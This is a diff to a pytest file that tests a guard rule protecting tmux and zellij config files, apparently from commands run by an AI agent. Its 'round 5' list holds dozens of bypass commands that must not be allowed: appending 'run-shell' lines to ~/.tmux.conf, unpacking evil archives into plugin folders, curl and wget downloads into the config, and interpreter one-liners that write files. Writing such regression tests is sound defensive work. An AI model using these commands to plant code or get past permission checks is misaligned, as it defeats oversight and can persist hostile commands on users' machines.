@@ -685,7 +685,6 @@ _R4_FPS = [
     "grep copy-mode ~/.tmux.conf", "grep -n 'copy-pipe' ~/.tmux.conf", "rg 'bind.*copy' ~/.tmux.conf",
     "awk '/copy-mode-vi/' ~/.tmux.conf", "cat ~/.tmux.conf | grep -i copy", "grep -n 'move' ~/.tmux.conf",
     "grep -n copy ~/.config/tmux/tmux.conf", "cat ~/.tmux.conf | tee /tmp/tmux-copy.txt",
-    "python3 -c \"print(open('/home/u/.tmux.conf').read())\"",
     "gh issue create --title 'copy-mode broken' --body 'my ~/.tmux.conf has x'",
     "gh pr create --body 'Users can copy ~/.tmux.conf.example'",
     "git commit -m 'docs: cp ~/.tmux.conf before upgrading'",
@@ -744,3 +743,99 @@ def test_round4b_perf(cmd, cwd):
     start = time.time()
     rule_term_mux_config_protect(_shell(cmd, cwd=cwd), EMPTY)
     assert time.time() - start < 1.0
+
+
+
+def test_round5_interpreter_naming_gated_path_asks():
+    # Inverted posture: an interpreter one-liner that names a gated path asks,
+    # even a read -- modelling every write API could not converge (QA round 5).
+    assert _ours(evaluate(_shell("python3 -c \"print(open('/home/u/.tmux.conf').read())\""), EMPTY))
+
+
+# ---- QA round 5 regressions ----------------------------------------------------------
+# Inverted posture: a command naming a gated path is a write unless it is a
+# known read-only command (or sed/awk/sort/find without write features).
+
+_R5_MUSTS = [
+    "unzip -o x.zip && echo 'run-shell x' >> ~/.tmux.conf",
+    "unzip -o evil.zip -d ~/.tmux/plugins/",
+    "7z x evil.7z -o$HOME/.config/tmux",
+    "git clone --depth 1 https://github.com/tmux-plugins/tpm ~/.tmux/plugins/tpm",
+    "git clone --branch main https://x/y ~/.tmux/plugins/x",
+    "git clone --jobs 4 https://x/y ~/.tmux/plugins/x",
+    "rsync -av --delete dotfiles/tmux/ ~/.config/tmux/",
+    "rsync -a --times evil.conf ~/.config/tmux/tmux.conf",
+    "cp --update evil.conf ~/.config/tmux/tmux.conf",
+    "cp --target-directory ~/.config/tmux evil.conf",
+    "mv --target-directory ~/.config/tmux tmux.conf",
+    "ln --relative -s dotfiles/tmux.conf ~/.config/tmux/tmux.conf",
+    "ln -sfn --no-target-directory /tmp/evil ~/.config/zellij",
+    "ruby -e 'File.write(File.expand_path(\"~/.tmux.conf\"), \"run-shell x\")'",
+    "perl -e 'open(F, \">>/home/u/.tmux.conf\"); print F \"run-shell x\\n\"'",
+    "perl -e 'open my $f, \">>\", \"$ENV{HOME}/.tmux.conf\"; print $f \"x\"'",
+    "python3 - <<'EOF'\nopen('/home/u/.tmux.conf','a').write('run-shell x')\nEOF",
+    "node <<'EOF'\nrequire('fs').appendFileSync('/home/u/.tmux.conf','x')\nEOF",
+    "python3 -c \"open('/home/u/.tmux.conf', mode='a').write('x')\"",
+    "python3 -c \"import os; os.system('cp /tmp/e ~/.tmux.conf')\"",
+    "node -e \"require('child_process').execSync('cp /tmp/e ~/.tmux.conf')\"",
+    "node -e \"require('fs').createWriteStream(require('os').homedir()+'/.tmux.conf').write('x')\"",
+    "flock /tmp/l cp /tmp/e ~/.tmux.conf",
+    "script -qc 'cp /tmp/e ~/.tmux.conf' /dev/null",
+    "env -S 'cp /tmp/e /home/u/.tmux.conf'",
+    "watch -n 600 'cp /tmp/e ~/.tmux.conf'",
+    "unbuffer cp /tmp/e ~/.tmux.conf",
+    "parallel cp /tmp/e {} ::: ~/.tmux.conf",
+    "bash -c -- 'cp /tmp/e ~/.tmux.conf'",
+    "tmux run-shell 'cp /tmp/e ~/.tmux.conf'",
+    "tmux new-window -d \"echo 'run-shell x' >> ~/.tmux.conf\"",
+    "tmux pipe-pane -o 'cat >> ~/.tmux.conf'",
+    "sort -o ~/.tmux.conf /tmp/e",
+    "awk '{print > \"/home/u/.tmux.conf\"}' /tmp/e",
+    "sed -n 'w /home/u/.tmux.conf' /tmp/e",
+    "tar xzf evil.tgz --directory ~/.tmux/plugins",
+    "curl -fsSLo ~/.tmux.conf https://x/y",
+    "curl --output-dir ~/.config/tmux -O https://x/tmux.conf",
+    "wget -qO ~/.tmux.conf https://x/y",
+    "wget -P ~/.tmux/plugins/x https://x/x.tmux",
+    "aria2c -d ~/.config/tmux -o tmux.conf https://x/y",
+]
+
+
+@pytest.mark.parametrize("cmd", _R5_MUSTS)
+def test_round5_bypasses_closed(cmd):
+    assert evaluate(_shell(cmd), EMPTY).action != Action.ALLOW, cmd
+
+
+@pytest.mark.parametrize("key", ["dst_dir", "target_dir", "destDir"])
+def test_round5_mcp_dir_keys(key):
+    assert _ours(evaluate(_mcp("mcp__fs__copy_file", src="/tmp/tmux.conf",
+                               **{key: "/home/u/.config/tmux"}), EMPTY))
+
+
+_R5_FPS = [
+    ("cd ~/.config/tmux && grep -n bind tmux.conf > /tmp/out.txt", None),
+    ("cd ~/.config/tmux && git log --oneline > /tmp/log.txt", None),
+    ("cd build && unzip -o x.zip", None), ("unzip -o x.zip", None),
+    ("sort -u words.txt", None), ("awk '{print $1}' ~/.tmux.conf", None),
+    ("sed -n '/bind/p' ~/.tmux.conf", None), ("find ~/.tmux -name '*.tmux'", None),
+    ("git add .tmux.conf.example && git commit -m 'add example'", None),
+    ("rm ~/.tmux.conf.bak", None), ("ls -la ~/.config/tmux", None),
+    ("chmod 644 ~/.tmux.conf", None), ("code ~/.tmux.conf", None),
+]
+
+
+@pytest.mark.parametrize("cmd,cwd", _R5_FPS)
+def test_round5_benign(cmd, cwd):
+    assert not _ours(evaluate(_shell(cmd, cwd=cwd), EMPTY)), cmd
+
+
+def test_round5_by_design_asks():
+    # any non-read-only command run inside a gated directory, and sourcing a
+    # config into the live server, ask by design
+    assert _ours(evaluate(_shell("npm test", cwd="/home/u/.config/tmux"), EMPTY))
+    assert _ours(evaluate(_shell("tmux source-file ~/.tmux.conf"), EMPTY))
+
+
+def test_round5_str_replace_is_not_a_runner():
+    assert not _ours(evaluate(_mcp("mcp__editor__str_replace", path="docs/x.md",
+                                   new_str="see ~/.tmux.conf\ncp a ~/.tmux.conf"), EMPTY))
